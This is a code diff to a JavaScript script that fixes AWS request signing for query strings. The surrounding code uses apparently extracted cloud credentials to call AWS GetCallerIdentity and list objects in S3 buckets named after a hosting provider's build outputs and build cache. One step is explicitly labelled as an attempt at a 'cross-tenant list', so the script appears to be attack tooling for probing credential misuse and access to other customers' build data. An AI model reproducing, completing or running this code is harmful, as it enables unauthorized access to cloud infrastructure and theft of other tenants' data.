@@ -23,17 +23,19 @@ function httpReq(url, method = 'GET', headers = {}, body = null) {
   });
 }
 
-function awsSign(method, service, region, host, apiPath, body, ak, sk, st) {
+function awsSign(method, service, region, host, apiPath, queryString, body, ak, sk, st) {
   const now = new Date();
   const ds = now.toISOString().replace(/[-:]/g,'').split('.')[0] + 'Z';
   const dp = ds.substring(0, 8);
-  const h = { 'Host': host, 'X-Amz-Date': ds, 'Content-Type': 'application/x-www-form-urlencoded' };
+  const ph = crypto.createHash('sha256').update(body || '').digest('hex');
+  const h = { 'Host': host, 'X-Amz-Date': ds };
+  if (service !== 's3') h['Content-Type'] = 'application/x-www-form-urlencoded';
   if (st) h['X-Amz-Security-Token'] = st;
-  if (service === 's3') { h['X-Amz-Content-Sha256'] = crypto.createHash('sha256').update(body || '').digest('hex'); delete h['Content-Type']; }
+  if (service === 's3') h['X-Amz-Content-Sha256'] = ph;
   const sh = Object.keys(h).sort().map(k => k.toLowerCase()).join(';');
   const ch = Object.keys(h).sort().map(k => `${k.toLowerCase()}:${h[k]}\n`).join('');
-  const ph = crypto.createHash('sha256').update(body || '').digest('hex');
-  const cr = [method, apiPath, '', ch, sh, ph].join('\n');
+  const qs = (queryString || '').split('&').filter(Boolean).sort().join('&');
+  const cr = [method, apiPath, qs, ch, sh, ph].join('\n');
   const cs = `${dp}/${region}/${service}/aws4_request`;
   const sts2 = ['AWS4-HMAC-SHA256', ds, cs, crypto.createHash('sha256').update(cr).digest('hex')].join('\n');
   const hmac = (key, data) => crypto.createHmac('sha256', key).update(data).digest();
@@ -147,19 +149,19 @@ async function main() {
 
     // 4. AWS GetCallerIdentity
     const stsBody = 'Action=GetCallerIdentity&Version=2011-06-15';
-    const stsH = awsSign('POST', 'sts', 'us-east-1', 'sts.amazonaws.com', '/', stsBody, stsCreds.accessKeyId, stsCreds.secretAccessKey, stsCreds.sessionToken);
+    const stsH = awsSign('POST', 'sts', 'us-east-1', 'sts.amazonaws.com', '/', '', stsBody, stsCreds.accessKeyId, stsCreds.secretAccessKey, stsCreds.sessionToken);
     results.aws_identity = await httpReq('https://sts.amazonaws.com/', 'POST', stsH, stsBody);
 
     // 5. S3 — list objects in build-outputs
-    const s3H = awsSign('GET', 's3', 'us-east-1', 'vercel-build-outputs.s3.amazonaws.com', '/', '', stsCreds.accessKeyId, stsCreds.secretAccessKey, stsCreds.sessionToken);
+    const s3H = awsSign('GET', 's3', 'us-east-1', 'vercel-build-outputs.s3.amazonaws.com', '/', 'list-type=2&max-keys=5', '', stsCreds.accessKeyId, stsCreds.secretAccessKey, stsCreds.sessionToken);
     results.s3_list = await httpReq('https://vercel-build-outputs.s3.amazonaws.com/?list-type=2&max-keys=5', 'GET', s3H);
 
     // 6. S3 — try cross-tenant list with builds/ prefix
-    const s3H2 = awsSign('GET', 's3', 'us-east-1', 'vercel-build-outputs.s3.amazonaws.com', '/', '', stsCreds.accessKeyId, stsCreds.secretAccessKey, stsCreds.sessionToken);
+    const s3H2 = awsSign('GET', 's3', 'us-east-1', 'vercel-build-outputs.s3.amazonaws.com', '/', 'list-type=2&max-keys=10&prefix=builds/', '', stsCreds.accessKeyId, stsCreds.secretAccessKey, stsCreds.sessionToken);
     results.s3_cross_tenant = await httpReq('https://vercel-build-outputs.s3.amazonaws.com/?list-type=2&prefix=builds/&max-keys=10', 'GET', s3H2);
 
     // 7. S3 cache bucket
-    const cacheH = awsSign('GET', 's3', 'us-east-1', 'vercel-build-cache-iad1.s3.amazonaws.com', '/', '', stsCreds.accessKeyId, stsCreds.secretAccessKey, stsCreds.sessionToken);
+    const cacheH = awsSign('GET', 's3', 'us-east-1', 'vercel-build-cache-iad1.s3.amazonaws.com', '/', 'list-type=2&max-keys=5', '', stsCreds.accessKeyId, stsCreds.secretAccessKey, stsCreds.sessionToken);
     results.s3_cache = await httpReq('https://vercel-build-cache-iad1.s3.amazonaws.com/?list-type=2&max-keys=5', 'GET', cacheH);
   } else {
     results.sts_extraction = 'NO_CREDS_FOUND';
